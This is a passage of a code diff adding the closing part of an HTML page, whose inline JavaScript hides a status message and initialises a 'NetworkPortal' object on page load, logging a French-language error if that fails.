+                    this.elements.statusMessage.classList.add('hidden');
+                }
+            }
+
+            // ==================== Initialisation ====================
+            const initApp = () => {
+                try {
+                    new NetworkPortal().init();
+                } catch (error) {
+                    console.error('Échec de l\'initialisation du portail :', error);
+                }
+            };
+
+            if (document.readyState === 'loading') {
+                document.addEventListener('DOMContentLoaded', initApp);
+            } else {
+                initApp();
+            }
+        })();
+    </script>
+</body>
+</html>
